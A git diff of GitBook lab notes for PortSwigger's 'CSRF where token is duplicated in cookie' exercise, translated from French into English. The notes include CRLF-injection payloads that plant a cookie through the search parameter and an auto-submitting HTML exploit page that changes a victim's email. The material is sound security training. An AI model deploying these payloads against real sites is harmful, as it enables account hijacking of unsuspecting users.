@@ -1,32 +1,51 @@
 ---
+description: >-
+  CSRF with Duplicated Token in a Double-Submit Cookie notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: repeat
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# CSRF with Duplicated Token in a Double-Submit Cookie
 
-# CSRF avrc jeton dupliqué dans un cookie (double submit)
-
-### CSRF where token is duplicated in cookie
+### CSRF Where Token Is Duplicated in Cookie
 
 {% embed url="https://portswigger.net/web-security/csrf/bypassing-token-validation/lab-token-duplicated-in-cookie" %}
 
 #### Description
 
-La fonctionnalité de changement d’e-mail de ce laboratoire est vulnérable à une attaque CSRF. Le site essaie d’utiliser la technique fragile du **« double submit »** : le même jeton CSRF est présent à la fois dans un champ de formulaire et dans un cookie. Cette protection est insuffisante si un attaquant peut forger une requête cross-site qui envoie un champ `csrf` contenant la même valeur.
+The email change functionality of this lab is vulnerable to a CSRF attack. The site tries to use the fragile technique of **"double submission"**: the same CSRF token is present in both a form field and a cookie. This protection is insufficient if an attacker can forge a cross-site query that sends a `CSRF` field containing the same value.
 
-#### Objectif
+#### Objective
 
-Héberger sur votre **exploit server** une page HTML qui, lorsque la visiteuse/le visiteur l’affiche, soumettra automatiquement une requête POST pour changer son adresse e-mail (résoudre le laboratoire).
+Hosting an HTML page on your **server** that, when the visitor displays, will automatically submit a POST request to change its e-email address (resolve the lab).
 
-#### Accès (identifiants)
+#### Access (identifiers)
 
-Vous pouvez vous connecter avec : `wiener : peter`
+You can connect with: `wiener: peter`
 
-#### Observations importantes (issues des essais)
+#### Observations Importantes (issues Des Essais)
 
-* La valeur du jeton CSRF dans le formulaire et la valeur du cookie sont identiques.
+* The value of the CSRF token in the form and the cookie value are identical.
 
 <figure><img src="../../.gitbook/assets/{A3218078-13B3-4C73-9A10-813EFAC89345}.png" alt=""><figcaption></figcaption></figure>
 
-#### Exemple d’injection CRLF (dans la barre d’adresse ou paramètre `search`)
+#### Example of CRLF Injection (in the `search` Address Bar or Parameter)
 
 <figure><img src="../../.gitbook/assets/{8DD3F6C9-958F-4354-AF2F-910DC7788C95}.png" alt=""><figcaption></figcaption></figure>
 
@@ -38,7 +57,7 @@ hello%0d%0aSet-Cookie:%20csrfKey=qzAd1Kd7ItFul6Ix3H1S3LSXicK8KCfO
 
 <figure><img src="../../.gitbook/assets/{C1986027-DA73-4D03-B999-244597E18743}.png" alt=""><figcaption></figcaption></figure>
 
-* Pour forcer l’envoi du cookie dans un contexte cross-site, il est utile de définir `SameSite=None` sur le cookie.
+* To force the cookie to be sent in a cross-site context, it is useful to set `SameSite=None` on the cookie.
 
 ```
 hello Set-Cookie: csrfKey=qzAd1Kd7ItFul6Ix3H1S3LSXicK8KCfO; SameSite=none
@@ -46,9 +65,9 @@ hello Set-Cookie: csrfKey=qzAd1Kd7ItFul6Ix3H1S3LSXicK8KCfO; SameSite=none
 hello%0d%0aSet-Cookie:%20csrfKey%3dqzAd1Kd7ItFul6Ix3H1S3LSXicK8KCfO%3b%20SameSite%3dnone
 ```
 
-#### Exploit HTML à déposer sur l’exploit server
+#### Exploit HTML to Deposit on the Exploit Server
 
-Voici un exemple de page qui place la valeur du jeton CSRF dans le champ `csrf`, définit l’e-mail ciblé, puis soumet le formulaire automatiquement en profitant de la requête d’image (qui déclenche la tentative d’écriture du cookie via la recherche) :
+Here is an example of a page that puts the CSRF token value in the `CSRF` field, defines the targeted email, and then submits the form automatically by taking advantage of the image query (which triggers the attempt to write the cookie via the search):
 
 ```html
 <form class="login-form" name="change-email-form" action="https://0a0c00eb04620591804903aa00c900fd.web-security-academy.net/my-account/change-email" method="POST">
@@ -56,5 +75,5 @@ Voici un exemple de page qui place la valeur du jeton CSRF dans le champ `csrf`,
       <input required="" type="hidden" name="csrf" value="qzAd1Kd7ItFul6Ix3H1S3LSXicK8KCfO">
 </form>
 
-<img  src="https://0a0c00eb04620591804903aa00c900fd.web-security-academy.net/?search=hello%0d%0aSet-Cookie:%20csrf%3dqzAd1Kd7ItFul6Ix3H1S3LSXicK8KCfO%3b%20SameSite%3dnone" onerror="document.forms[0].submit();"> 
+<img  src="https://0a0c00eb04620591804903aa00c900fd.web-security-academy.net/?search=hello%0d%0aSet-Cookie:%20csrf%3dqzAd1Kd7ItFul6Ix3H1S3LSXicK8KCfO%3b%20SameSite%3dnone" onerror="document.forms[0].submit();">
 ```
